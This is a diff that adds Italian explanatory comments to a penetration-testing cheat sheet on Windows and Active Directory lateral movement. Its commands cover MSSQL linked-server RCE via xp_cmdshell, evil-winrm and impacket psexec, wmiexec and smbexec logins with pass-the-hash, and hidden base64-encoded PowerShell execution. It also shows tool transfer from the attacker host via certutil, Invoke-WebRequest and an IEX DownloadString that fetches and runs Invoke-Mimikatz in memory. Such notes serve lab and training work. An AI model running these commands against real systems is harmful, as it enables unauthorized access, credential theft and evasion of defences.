@@ -344,6 +344,9 @@ Se il database SQL corrente ha server remoti collegati (*Linked Servers*), puoi 
 ```bash
 # 1. Mappatura automatica dei Linked Servers con NetExec:
 #> Scopre i server SQL collegati: un link che gira come sysadmin apre RCE sull'altra istanza, spesso più privilegiata
+#- netexec mssql $IP : modulo MSSQL di NetExec
+#- -u $USER -p $PASS : credenziali valide
+#- -M enum_links : modulo che enumera i linked server SQL configurati
 netexec mssql $IP -u $USER -p $PASS -M enum_links
 
 # 2. Query manuale all'interno di impacket-mssqlclient:
@@ -365,14 +368,20 @@ SQL> EXEC ('xp_cmdshell ''whoami''') AT [LINKED_SERVER];
 ```bash
 # 1. Accesso con Password in chiaro
 #> La shell interattiva primaria su Windows: funziona se l'utente è nel gruppo "Remote Management Users"
+#- evil-winrm : shell interattiva su WinRM (porta 5985/5986)
+#- -i $IP : IP del bersaglio
+#- -u $USER : username
+#- -p $PASS : password in chiaro
 evil-winrm -i $IP -u $USER -p $PASS
 
 # 2. Accesso con Pass-The-Hash (NTLM Hash completo o solo parte NT)
 #> Stesso accesso usando l'hash NTLM al posto della password: non serve craccare, l'hash basta per loggarsi
+#- -H $HASH : hash NTLM al posto della password (Pass-the-Hash)
 evil-winrm -i $IP -u $USER -H $HASH
 
 # 3. Accesso specificando directory locale di script PowerShell (caricamento in memoria)
 #> Monta una cartella di script PS nella sessione per caricarli in RAM (es. winPEAS/Mimikatz) evitando il disco
+#- -s /opt/privesc_scripts/ : cartella di script PS da caricare in memoria nella sessione
 evil-winrm -i $IP -u $USER -p $PASS -s /opt/privesc_scripts/
 # All'interno della sessione puoi lanciare direttamente: Invoke-Mimikatz.ps1 o winPEAS.ps1
 ```
@@ -381,16 +390,21 @@ evil-winrm -i $IP -u $USER -p $PASS -s /opt/privesc_scripts/
 ```bash
 # --- PsExec (Crea servizio temporaneo come SYSTEM) ---
 #> Shell SYSTEM immediata creando un servizio: rumoroso (lo vede l'AV) ma potente, funziona anche con hash
+#- impacket-psexec $DOMAIN/$USER:$PASS@$IP : esecuzione come SYSTEM, formato dominio/utente:pass@host
+#- -hashes :$HASH : Pass-the-Hash (solo parte NT, LM vuoto prima dei due punti)
 impacket-psexec $DOMAIN/$USER:$PASS@$IP
 impacket-psexec -hashes :$HASH $DOMAIN/$USER@$IP
 
 # --- WMIExec (Esecuzione semi-interattiva stealth via WMI) ---
 #> Più furtivo di psexec: esegue comandi via WMI senza creare servizi né toccare il disco
+#- impacket-wmiexec ...@$IP : esecuzione comandi via WMI (nessun servizio creato)
+#- -hashes :$HASH : Pass-the-Hash (solo NT hash)
 impacket-wmiexec $DOMAIN/$USER:$PASS@$IP
 impacket-wmiexec -hashes :$HASH $DOMAIN/$USER@$IP
 
 # --- SMBExec (Esecuzione via Named Pipes SMB) ---
 #> Alternativa via named pipe SMB quando psexec/wmiexec sono bloccati o monitorati
+#- impacket-smbexec ...@$IP : esecuzione via named pipe SMB (stesso formato credenziali)
 impacket-smbexec $DOMAIN/$USER:$PASS@$IP
 ```
 
@@ -402,6 +416,10 @@ impacket-smbexec $DOMAIN/$USER:$PASS@$IP
 
 # 2. Esecuzione del payload Base64 UTF-16LE:
 #> Windows accetta payload codificati con -enc (base64 UTF-16LE): comodo per eludere virgolette e filtri sulla riga di comando
+#- powershell : interprete PowerShell
+#- -nop : NoProfile, non carica il profilo utente (più veloce e silenzioso)
+#- -w hidden : WindowStyle Hidden, nessuna finestra visibile
+#- -enc <BASE64> : esegue il comando codificato in base64 UTF-16LE
 powershell -nop -w hidden -enc <BASE64_UTF16_STRING>
 ```
 
@@ -413,10 +431,19 @@ powershell -nop -w hidden -enc <BASE64_UTF16_STRING>
 ```powershell
 # 1. Certutil (Built-in su tutte le versioni Windows):
 #> Living-off-the-land: scarica tool dal tuo server HTTP usando un binario già presente in Windows
+#- certutil : utility certificati di Windows, abusata per scaricare file
+#- -urlcache : opera sulla cache URL (permette il download da una URL)
+#- -f : forza (sovrascrive / ignora la cache)
+#- -split : salva il contenuto scaricato su file
+#- http://$TUN0/... winPEASany.exe : URL sorgente e nome file di destinazione
 certutil -urlcache -f -split http://$TUN0/winPEASany.exe winPEASany.exe
 
 # 2. PowerShell Invoke-WebRequest / DownloadFile:
 #> Download via PowerShell: iwr è il più semplice, WebClient funziona anche sulle versioni PS più vecchie
+#- iwr (Invoke-WebRequest) : scarica una risorsa HTTP
+#- -uri http://$TUN0/... : URL sorgente
+#- -OutFile winPEAS.exe : nome del file salvato localmente
+#- WebClient.DownloadFile(url, dest) : alternativa .NET, funziona anche su PowerShell vecchi
 iwr -uri http://$TUN0/winPEASany.exe -OutFile winPEAS.exe
 (New-Object System.Net.WebClient).DownloadFile('http://' + $TUN0 + '/nc.exe', 'nc.exe')
 
@@ -429,6 +456,10 @@ IEX(New-Object Net.WebClient).DownloadString('http://' + $TUN0 + '/Invoke-Mimika
 ```bash
 # 1. Sulla tua macchina Kali (avvia server SMB con supporto SMB2):
 #> Monta una share SMB dalla tua Kali: trasferimento comodo quando HTTP è filtrato o vuoi eseguire via UNC
+#- impacket-smbserver : avvia un server SMB sulla tua Kali
+#- share : nome della share esposta
+#- files/ : cartella locale servita come share
+#- -smb2support : abilita SMB2/3 (necessario per i Windows moderni)
 impacket-smbserver share files/ -smb2support
 
 # 2. Sul Target Windows: esegui direttamente o copia il file:
